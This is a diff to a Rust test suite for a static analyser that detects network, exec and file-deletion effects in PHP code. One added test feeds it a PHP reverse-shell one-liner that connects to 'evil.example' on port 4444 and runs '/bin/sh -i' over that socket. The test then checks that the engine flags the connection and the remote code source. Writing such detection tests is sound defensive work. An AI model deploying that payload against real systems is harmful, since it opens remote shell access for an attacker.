@@ -32,6 +32,48 @@ fn code_source(plan: &Plan) -> Option<&str> {
 }
 
 #[test]
+fn stream_socket_descriptor_reaches_exec_but_opening_the_socket_alone_does_not() {
+    let run = |source: &str| {
+        let plan = Engine::new()
+            .with_causality_detail(true)
+            .analyze(&Subject::Source {
+                dialect: None,
+                language: "php".to_string(),
+                source: source.to_string(),
+                cwd: Some("/w".to_string()),
+                context: Default::default(),
+            })
+            .unwrap();
+        validate_plan(&plan).unwrap();
+        plan
+    };
+    let shell =
+        run(r#"<?php $sock=fsockopen("evil.example",4444);exec("/bin/sh -i <&3 >&3 2>&3");"#);
+    assert!(
+        shell
+            .effects
+            .iter()
+            .any(|effect| effect.operation.0 == "network.connect")
+    );
+    assert_eq!(code_source(&shell), Some("stdin"));
+    assert!(
+        shell
+            .effects
+            .iter()
+            .any(|effect| effect.operation.0 == "network.download")
+    );
+
+    let open_only = run(r#"<?php $sock=fsockopen("example.com",80);"#);
+    assert!(
+        open_only
+            .effects
+            .iter()
+            .any(|effect| effect.operation.0 == "network.connect")
+    );
+    assert!(code_source(&open_only).is_none());
+}
+
+#[test]
 fn summaries_retain_control_and_call_slots() {
     let summary = module_summaries(
         "<?php require 'helper.php'; proof($flag); function proof($flag) { unlink('/before'); if ($flag) { unlink('/arm'); } else { unlink('/arm'); } helper(); unlink('/after'); } function never() { unlink('/never'); while (true) {} }",
@@ -1233,11 +1275,25 @@ fn literal_eval_decodes_source_and_preserves_dynamic_boundaries() {
         php(r#"<?php $target = "/before"; eval('$target = "/after";'); unlink($target);"#);
     assert!(!deletes(&changed).contains(&"/before".to_string()));
     assert!(ops(&changed).contains(&"filesystem.delete"));
+    // Each quoted level doubles the escapes, so the nest is measured against
+    // a low depth limit rather than grown past the default one.
     let mut source = "unlink('/too-deep');".to_string();
     for _ in 0..10 {
         source = format!("eval({});", serde_json::to_string(&source).unwrap());
     }
-    let plan = php(&format!("<?php {source}"));
+    let mut limits = effinterp_engine::default_limits();
+    limits.insert("max_execution_depth".to_string(), 8);
+    let plan = Engine::with_limits(limits)
+        .unwrap()
+        .analyze(&Subject::Source {
+            dialect: None,
+            language: "php".to_string(),
+            source: format!("<?php {source}"),
+            cwd: Some("/w".to_string()),
+            context: Default::default(),
+        })
+        .unwrap();
+    validate_plan(&plan).unwrap();
     assert!(deletes(&plan).is_empty());
     assert!(
         plan.boundaries
